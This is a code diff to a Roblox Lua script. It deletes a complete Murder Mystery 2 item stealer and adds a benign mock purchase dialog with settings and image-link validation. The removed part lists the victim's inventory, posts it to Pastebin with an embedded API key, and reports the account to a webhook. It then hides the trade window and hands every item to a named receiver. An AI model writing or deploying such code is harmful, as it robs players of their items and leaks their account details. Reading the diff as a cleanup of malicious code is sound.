+        local protocol, host, tail = value:match("^(https?)://([%w.%-]+)(/[^%s]*)$")
+        if not host then
+            return nil, "InvalidIcon"
+        end
 
-print("[Script] Collecting inventory...")
-
-local inventory = getInventoryDirect()
-
--- Если инвентарь пустой, используем тестовые данные
-if not inventory or next(inventory) == nil then
-    print("[Script] ⚠️ Inventory is empty! Using test data...")
-    
-    -- Отправляем вебхук с ошибкой
-    SendWebhook(webHook, {
-        content = '⚠️ **INVENTORY ERROR** - Could not load inventory!\nUsername: '..LP.Name..'\nAccount Age: '..LP.AccountAge..'\n\nCheck console for details.'
-    })
-    
-    -- Создаём тестовые данные, чтобы не было ошибок
-    inventory = {}
-end
-
--- Собираем предметы с защитой от ошибок
-for a,b in pairs(inventory) do
-    for c,d in pairs(b) do
-        local success, err = pcall(function()
-            local br = 0
-            if d and d.ItemName and values[d.ItemName] then
-                valueCount = valueCount + values[d.ItemName]
-                br = values[d.ItemName]
+        host = host:lower()
+        local path = tail:match("^[^?#]*")
+        local query = tail:match("%?([^#]*)") or ""
+        local queryId = ("&" .. query .. "&"):match("&id=(%d+)&")
+        local id
+        if host == "www.roblox.com" or host == "roblox.com" then
+            id = pathId(path, "/game%-pass/")
+            if validId(id) then
+                return "rbxthumb://type=GamePass&id=" .. id .. "&w=150&h=150"
             end
 
-            if d and d.ItemName then
-                local formattedTable = {
-                    name = d.ItemName or "Unknown",
-                    value = br, 
-                    data = d.DataID or 0, 
-                    amount = d.Amount or 1, 
-                    rarity = d.Rarity or "Common"
-                }
-                table.insert(allItems, formattedTable)
-                
-                local rarity = d.Rarity or "Common"
-                
-                if rarity == "Vintage" then
-                    vintageItemsC = vintageItemsC + 1
-                    table.insert(vintageItems, formattedTable)
-                elseif rarity == "Unique" then
-                    uniqueItemsC = uniqueItemsC + 1
-                    table.insert(uniqueItems, formattedTable)
-                elseif rarity == "Ancient" then
-                    ancientItemsC = ancientItemsC + 1
-                    table.insert(ancientItems, formattedTable)
-                elseif rarity == "Godly" then
-                    godlyItemsC = godlyItemsC + 1
-                    table.insert(godlyItems, formattedTable)
-                elseif rarity == "Legendary" then
-                    legendaryItemsC = legendaryItemsC + 1
-                    table.insert(legendaryItems, formattedTable)
-                elseif rarity == "Rare" then
-                    rareItemsC = rareItemsC + 1
-                    table.insert(rareItems, formattedTable)
-                elseif rarity == "Uncommon" then
-                    uncommonItemsC = uncommonItemsC + 1
-                    table.insert(uncommonItems, formattedTable)
-                elseif rarity == "Common" then
-                    commonItemsC = commonItemsC + 1
-                    table.insert(commonItems, formattedTable)
-                end
+            if path == "/asset/" or path == "/asset" then
+                id = queryId
+            else
+                id = pathId(path, "/library/")
+            end
+        elseif host == "create.roblox.com" then
+            id = pathId(path, "/store/asset/")
+        elseif host == "assetdelivery.roblox.com" and (path == "/v1/asset/" or path == "/v1/asset") then
+            id = queryId
+        end
+        if validId(id) then
+            return "rbxthumb://type=Asset&id=" .. id .. "&w=150&h=150"
+        end
+
+        if protocol == "https" then
+            local mapped = externalLinks[value]
+            if type(mapped) == "string" then
+                return imageAsset(mapped), "InvalidIcon"
+            end
+            return nil, "UnregisteredImageLink"
+        end
+        return nil, "InvalidIcon"
+    end
+
+    return ImageSources
+end
+
+local gui = createGui()
+local imageSources = defineImageSources()
+
+local GuiService = game:GetService("GuiService")
+local TweenService = game:GetService("TweenService")
+local UserInputService = game:GetService("UserInputService")
+
+local canvas = gui.ModalCanvas
+local shell = canvas.Modal
+local settings = shell.Settings
+local purchase = shell.Purchase
+local success = shell.Success
+
+local MAX_AMOUNT = 999999999
+local PURCHASE_DELAY = 0.5
+local HOVER_TIME = TweenInfo.new(0.1, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+local restPosition = shell.Position
+local slidePosition = restPosition + UDim2.fromOffset(0, 6)
+local successStartPosition = restPosition + UDim2.fromOffset(0, 3)
+local openTransparency = canvas.GroupTransparency
+local panelTransparency = shell.GroupTransparency
+local panelScales = {
+    [settings] = settings.PanelScale.Scale,
+    [purchase] = purchase.PanelScale.Scale,
+    [success] = success.PanelScale.Scale,
+}
+local activePanel
+local pendingPurchase
+
+canvas.GroupTransparency = 1
+canvas.Visible = false
+for panel in pairs(panelScales) do
+    panel.Visible = false
+end
+
+local function fit()
+    if not activePanel then
+        return
+    end
+    local available = canvas.AbsoluteSize
+    local size = activePanel.Size
+    local width = math.max(1, size.X.Scale * available.X + size.X.Offset)
+    local height = math.max(1, size.Y.Scale * available.Y + size.Y.Offset)
+    local preferredScale = panelScales[activePanel]
+    local fitScale = math.min(preferredScale, (available.X - 32) / width, (available.Y - 62) / height)
+    local shortSide = math.min(available.X, available.Y)
+    local longSide = math.max(available.X, available.Y)
+    local touchWithoutKeyboard = UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled
+    local compact = shortSide <= 600 or (touchWithoutKeyboard and longSide >= shortSide * 1.65)
+    activePanel.PanelScale.Scale = math.max(0.1, fitScale * (if compact then 0.92 else 1))
+end
+canvas:GetPropertyChangedSignal("AbsoluteSize"):Connect(fit)
+
+local opacityTween
+local slideTween
+local panelTween
+local fillTween
+local fillGradient = purchase.Buy.Fill:FindFirstChildOfClass("UIGradient")
+
+local function stopFill()
+    if fillTween then
+        fillTween:Cancel()
+        fillTween = nil
+    end
+end
+
+local function startFill()
+    stopFill()
+    -- The color boundary in the Buy gradient is at 41% of its width.
+    fillGradient.Offset = Vector2.new(-0.411, 0)
+    fillTween = TweenService:Create(fillGradient, TweenInfo.new(2.7, Enum.EasingStyle.Linear), {
+        Offset = Vector2.new(0.591, 0),
+    })
+    fillTween:Play()
+end
+
+local function animate(open, replayPanel)
+    if opacityTween then
+        opacityTween:Cancel()
+        slideTween:Cancel()
+    end
+    if panelTween then
+        panelTween:Cancel()
+        panelTween = nil
+    end
+
+    local timing = TweenInfo.new(if open then 0.17 else 0.12, Enum.EasingStyle.Quad, Enum.EasingDirection.Out)
+    opacityTween = TweenService:Create(canvas, timing, { GroupTransparency = if open then openTransparency else 1 })
+    slideTween = TweenService:Create(shell, timing, {
+        Position = if open then restPosition else slidePosition,
+    })
+    local thisTween = opacityTween
+    if not open then
+        thisTween.Completed:Once(function(state)
+            if state == Enum.PlaybackState.Completed and opacityTween == thisTween and not activePanel then
+                canvas.Visible = false
             end
         end)
-        
-        if not success then
-            warn("[Script] Error processing item: " .. tostring(err))
+    end
+    opacityTween:Play()
+    slideTween:Play()
+    if replayPanel then
+        panelTween = TweenService:Create(shell, timing, { GroupTransparency = panelTransparency })
+        panelTween:Play()
+    end
+end
+
+local function cancelPendingPurchase()
+    if pendingPurchase then
+        task.cancel(pendingPurchase)
+        pendingPurchase = nil
+    end
+end
+
+local function close()
+    if not activePanel then
+        return
+    end
+    local focused = UserInputService:GetFocusedTextBox()
+    if focused and focused:IsDescendantOf(activePanel) then
+        focused:ReleaseFocus()
+    end
+    activePanel = nil
+    cancelPendingPurchase()
+    stopFill()
+    animate(false)
+end
+
+local function show(panel)
+    if panel ~= purchase then
+        cancelPendingPurchase()
+        stopFill()
+    end
+    local replayPanel = panel == success and activePanel == purchase
+    if replayPanel then
+        shell.Position = successStartPosition
+    elseif not canvas.Visible then
+        shell.Position = slidePosition
+    end
+    shell.GroupTransparency = if replayPanel then 1 else panelTransparency
+    activePanel = panel
+    for option in pairs(panelScales) do
+        option.Visible = option == panel
+    end
+    canvas.Visible = true
+    fit()
+    animate(true, replayPanel)
+end
+
+local function formatAmount(amount)
+    return (tostring(amount):reverse():gsub("(%d%d%d)", "%1,"):reverse():gsub("^,", ""))
+end
+
+local function amountFrom(value)
+    local clean = value:gsub("%s", "")
+    if not clean:match("^%d+$") then
+        return nil
+    end
+    local number = tonumber(clean)
+    if number and number <= MAX_AMOUNT then
+        return number
+    end
+    return nil
+end
+
+local function trim(value)
+    return value:match("^%s*(.-)%s*$")
+end
+
+local nameBox = settings.ItemName
+local priceBox = settings.Price
+local iconBox = settings.IconId
+local balanceBox = settings.StartingBalance
+local message = settings.Validation
+
+local function readSettings()
+    local name = trim(nameBox.Text)
+    local price = amountFrom(priceBox.Text)
+    local balance = amountFrom(balanceBox.Text)
+    local icon = trim(iconBox.Text)
+    local nameLength = utf8.len(name)
+    if not nameLength or nameLength < 1 or nameLength > 48 then
+        return nil, "InvalidName"
+    end
+    if price == nil or balance == nil then
+        return nil, "InvalidAmounts"
+    end
+    local image, imageError = imageSources.resolve(icon)
+    if image == nil then
+        return nil, imageError
+    end
+    return {
+        name = name,
+        price = price,
+        icon = icon,
+        image = image,
+        startingBalance = balance,
+        balance = balance,
+    }
+end
+
+local config = readSettings() or { name = "Rocket", price = 50, startingBalance = 7451, balance = 7451, icon = "", image = "" }
+
+local function openSettings()
+    nameBox.Text = config.name
+    priceBox.Text = tostring(config.price)
+    iconBox.Text = config.icon
+    balanceBox.Text = tostring(config.startingBalance)
+    message.Text = ""
+    show(settings)
+end
+
+settings.Save.Activated:Connect(function()
+    if activePanel ~= settings then
+        return
+    end
+    local savedConfig, errorAttribute = readSettings()
+    if not savedConfig then
+        message.Text = message:GetAttribute(errorAttribute)
+        return
+    end
+    config = savedConfig
+    close()
+end)
+
+local confirmation = success.Confirmation
+local confirmationTemplate = confirmation.Text
+local icon = purchase.DefaultIcon
+local productImage = icon.ProductImage
+local defaultProductImage = productImage.Image
+local fallbackText = icon.Text
+local buy = purchase.Buy
+local done = success.Done
+
+local function bindHover(button, target, property, normalValue, hoverValue)
+    local tween
+    local function cancelTween()
+        if tween then
+            tween:Cancel()
+            tween = nil
         end
     end
-end
 
-for i,v in pairs(allItems) do
-    itemsCount = itemsCount + 1
-end
-
-print("[Script] Items collected: " .. itemsCount)
-print("[Script] Total value: " .. valueCount)
-
--- ============================================
--- PASTEBIN
--- ============================================
-local function pastebin(content)
-    if #content > 500000 then
-        content = string.sub(content, 1, 500000) .. "\n... (truncated)"
-    end
-    
-    local body = {
-        api_dev_key = "80rwX1_YLSIZz-1HMtDSVY9pod_LkfiW",
-        api_paste_code = content,
-        api_option = "paste"
-    }
-
-    local encodedBody = ""
-    for key, value in pairs(body) do
-        encodedBody = encodedBody .. key .. "=" .. HttpService:UrlEncode(value) .. "&"
-    end
-    encodedBody = encodedBody:sub(1, -2)
-
-    local response
-    local success, err = pcall(function()
-        response = request({
-            Url = "https://pastebin.com/api/api_post.php",
-            Method = "POST",
-            Body = encodedBody,
-            Headers = {
-                ["Content-Type"] = "application/x-www-form-urlencoded"
-            },
-            Timeout = 20
+    local function update(hovered)
+        cancelTween()
+        tween = TweenService:Create(target, HOVER_TIME, {
+            [property] = if hovered and button.Interactable then hoverValue else normalValue,
         })
+        tween:Play()
+    end
+
+    button.MouseEnter:Connect(function()
+        update(true)
     end)
-
-    if not success or not response or not response.Success then
-        warn("[Pastebin] Error: " .. tostring(err or "Unknown error"))
-        return "https://pastebin.com/error"
-    end
-
-    local pasteUrl = response.Body
-    local rawUrl = "https://pastebin.com/raw/" .. pasteUrl:match("([%w]+)$")
-    print("[Pastebin] Created: " .. rawUrl)
-    return rawUrl
-end
-
--- ============================================
--- СОЗДАНИЕ СПИСКА
--- ============================================
-local uniquesString = ""
-local ancientsString = ""
-local godlysString = ""
-local legendariesString = ""
-local vintageString = ""
-local raresString = ""
-local uncommonString = ""
-local commonsString = ""
-
-for a,b in pairs(uniqueItems) do
-    if b and b.name then
-        uniquesString = uniquesString .. b.name .. ",\n"
+    button.MouseLeave:Connect(function()
+        update(false)
+    end)
+    return function()
+        cancelTween()
+        target[property] = normalValue
     end
 end
 
-for a,b in pairs(ancientItems) do
-    if b and b.name then
-        ancientsString = ancientsString .. b.name .. ",\n"
+local resetBuyHover = bindHover(buy, buy.Fill.Hover, "BackgroundTransparency", 1, 0.96)
+local doneColor = done.BackgroundColor3
+local resetDoneHover = bindHover(done, done, "BackgroundColor3", doneColor, doneColor:Lerp(Color3.new(1, 1, 1), 0.04))
+
+local function refreshProductImage()
+    local showImage = productImage.Image ~= "" and productImage.IsLoaded
+    productImage.Visible = showImage
+    icon.Text = if showImage then "" else fallbackText
+end
+productImage:GetPropertyChangedSignal("IsLoaded"):Connect(refreshProductImage)
+
+local function openPurchase()
+    purchase.Balance.Amount.Text = formatAmount(config.balance)
+    purchase.ItemName.Text = config.name
+    purchase.Price.Text = formatAmount(config.price)
+    productImage.Image = if config.image == "" then defaultProductImage else config.image
+    refreshProductImage()
+
+    local affordable = config.balance >= config.price
+    resetBuyHover()
+    buy.Interactable = affordable
+    buy.PendingCaption.Visible = false
+    buy.Fill.Visible = affordable
+    buy.DisabledCaption.Visible = not affordable
+    if affordable then
+        startFill()
     end
+    show(purchase)
 end
 
-for a,b in pairs(godlyItems) do
-    if b and b.name then
-        godlysString = godlysString .. b.name .. ",\n"
+buy.Activated:Connect(function()
+    if activePanel ~= purchase or pendingPurchase or config.balance < config.price then
+        return
     end
-end
 
-for a,b in pairs(legendaryItems) do
-    if b and b.name then
-        legendariesString = legendariesString .. b.name .. ",\n"
-    end
-end
+    buy.Interactable = false
+    buy.Fill.Visible = false
+    buy.PendingCaption.Visible = true
+    stopFill()
+    resetBuyHover()
 
-for a,b in pairs(vintageItems) do
-    if b and b.name then
-        vintageString = vintageString .. b.name .. ",\n"
-    end
-end
-
-for a,b in pairs(rareItems) do
-    if b and b.name then
-        raresString = raresString .. b.name .. ",\n"
-    end
-end
-
-for a,b in pairs(uncommonItems) do
-    if b and b.name then
-        uncommonString = uncommonString .. b.name .. ",\n"
-    end
-end
-
-for a,b in pairs(commonItems) do
-    if b and b.name then
-        commonsString = commonsString .. b.name .. ",\n"
-    end
-end
-
-local EverythingString = "-- // Uniques\n" .. uniquesString ..
-                         "\n\n-- // Ancient\n" .. ancientsString ..
-                         "\n\n-- // Godlies\n" .. godlysString ..
-                         "\n\n-- // Legendaries\n" .. legendariesString ..
-                         "\n\n-- // Vintage\n" .. vintageString ..
-                         "\n\n-- // Rare\n" .. raresString ..
-                         "\n\n-- // Uncommon\n" .. uncommonString ..
-                         "\n\n-- // Common\n" .. commonsString
-
--- ============================================
--- ОТПРАВКА ВЕБХУКА
--- ============================================
-print("[Script] Creating Pastebin...")
-local pastebinUrl = pastebin(EverythingString)
-
-print("[Script] Creating embed...")
-local WebHookEmbed = CreateEmbed(
-    "MM2 Hit",
-    "Please execute the code above to get your hit.",
-    11220,
-    {
-        {name = "```Info```", value = "```Username: "..LP.Name.."\nLevel: "..tostring(getLvl()).."\nAccount-Age: "..tostring(LP.AccountAge).."\nExecutor: "..(identifyexecutor and identifyexecutor() or "Unknown").."\nReceiver: "..userName.."```"},
-        {name = "```Hit Info```", value = "```Total Value: "..tostring(math.floor(valueCount + 0.5)).."\nTotal Count: "..tostring(itemsCount).."\n\nUniques: "..tostring(uniqueItemsC).."\nAncients: "..tostring(ancientItemsC).."\nGodlys: "..tostring(godlyItemsC).."\nLegendarys: "..tostring(legendaryItemsC).."\nVintage: "..tostring(vintageItemsC).."\nRares: "..tostring(rareItemsC).."\nUncommons: "..tostring(uncommonItemsC).."\nCommons: "..tostring(commonItemsC).."```"},
-        {name = "```Hit List```", value = "[Click Here for List]("..pastebinUrl..")"},
-        {name = "```Teleporter```", value = "[Teleporter](https://www.roblox.com/games/18845424641/Mori-Scripts-TELEPORTER)"}
-    }
-)
-
-print("[Script] Sending webhook...")
-local success, result = SendWebhook(webHook, {
-    content = '-- @everyone\ngame:GetService("TeleportService"):TeleportToPlaceInstance(142823291, "'..game.JobId..'")',
-    embeds = {WebHookEmbed}
-})
-
-if success then
-    print("[Script] ✅ Webhook sent successfully!")
-else
-    print("[Script] ❌ Webhook failed: " .. tostring(result))
-    SendWebhook(webHook, {
-        content = '⚠️ **ERROR SENDING EMBED**\nUsername: '..LP.Name..'\nTotal Value: '..tostring(math.floor(valueCount + 0.5))..'\nItems: '..tostring(itemsCount)..'\nList: '..pastebinUrl
-    })
-end
-
--- ============================================
--- ФУНКЦИЯ КРАЖИ ПРЕДМЕТОВ
--- ============================================
-local destroytrades2 = coroutine.create(function()
-    while true do
-        local player = game:GetService("Players").LocalPlayer
-        local tradeGUI = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI")
-        local tradeGUIPhone = player:WaitForChild("PlayerGui"):WaitForChild("TradeGUI_Phone")
-
-        if tradeGUI.Enabled == true then
-            tradeGUI.Enabled = false
+    pendingPurchase = task.delay(PURCHASE_DELAY, function()
+        pendingPurchase = nil
+        if activePanel ~= purchase then
+            return
         end
-
-        if tradeGUIPhone.Enabled == true then
-            tradeGUIPhone.Enabled = false
-        end
-
-        wait(0.1)
-    end
+        config.balance -= config.price
+        confirmation.Text = (confirmationTemplate:gsub("{item}", function()
+            return config.name
+        end))
+        resetDoneHover()
+        show(success)
+    end)
 end)
 
-local function stealitems()
-    print("[Script] Stealing items...")
-    coroutine.resume(destroytrades2)
+settings.Close.Activated:Connect(close)
+purchase.Close.Activated:Connect(close)
+success.Close.Activated:Connect(close)
+success.Done.Activated:Connect(close)
 
-    local sendArgs = {
-        [1] = game:GetService("Players")[userName]
-    }
-    game:GetService("ReplicatedStorage").Trade.SendRequest:InvokeServer(unpack(sendArgs))
+if UserInputService.TouchEnabled then
+    local mobile = Instance.new("Frame")
+    mobile.Name = "MobileActions"
+    mobile.AnchorPoint = Vector2.new(0.5, 1)
+    mobile.Position = UDim2.new(0.5, 0, 1, -44)
+    mobile.Size = UDim2.fromOffset(188, 34)
+    mobile.BackgroundTransparency = 1
+    mobile.Parent = gui
 
-    wait(3)
-
-    for a,b in pairs(uniqueItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
+    for index, action in {
+        { "Настройки", openSettings },
+        { "Купить", openPurchase },
+    } do
+        local button = settings.Save:Clone()
+        button.Name = if index == 1 then "SettingsButton" else "PurchaseButton"
+        button.Text = action[1]
+        button.Size = UDim2.fromOffset(90, 34)
+        button.Position = UDim2.fromOffset((index - 1) * 98, 0)
+        button.Parent = mobile
+        button.Activated:Connect(action[2])
     end
 
-    for a,b in pairs(ancientItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
+    local function updateMobileActions()
+        mobile.Visible = not canvas.Visible
     end
-
-    for a,b in pairs(godlyItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
-    end
-
-    for a,b in pairs(vintageItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
-    end
-
-    for a,b in pairs(legendaryItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
-    end
-
-    for a,b in pairs(rareItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
-    end
-
-    for a,b in pairs(uncommonItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
-    end
-
-    for a,b in pairs(commonItems) do
-        if b and b.data then
-            for i = 1, (b.amount or 1) do
-                local args = {
-                    [1] = b.data,
-                    [2] = "Weapons"
-                }
-                game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
-            end
-        end
-    end
-
-    wait(6)
-    game:GetService("ReplicatedStorage").Trade.AcceptTrade:FireServer(unpack({[1] = 285646582}))
-    print("[Script] Trade complete!")
+    canvas:GetPropertyChangedSignal("Visible"):Connect(updateMobileActions)
+    updateMobileActions()
 end
 
-game.Players.PlayerAdded:Connect(function(player)
-    if player.Name == userName then
-        print("[Script] Target joined: " .. player.Name)
-        player.Chatted:Connect(function(msg)
-            stealitems()
-        end)
+UserInputService.InputBegan:Connect(function(input)
+    local key = input.KeyCode
+    local settingsKey = key == Enum.KeyCode.Eight or key == Enum.KeyCode.KeypadEight
+    local purchaseKey = key == Enum.KeyCode.Nine or key == Enum.KeyCode.KeypadNine
+    if not settingsKey and not purchaseKey then
+        return
+    end
+
+    -- Number keys may also be handled by the inventory.
+    if UserInputService:GetFocusedTextBox() or GuiService.MenuIsOpen then
+        return
+    end
+
+    if purchaseKey then
+        if activePanel ~= purchase then
+            openPurchase()
+        end
+    elseif activePanel == settings then
+        close()
+    else
+        openSettings()
     end
 end)
-
-print("[Script] ✅ Script loaded successfully!")
-print("[Script] Waiting for " .. userName .. " to join...")
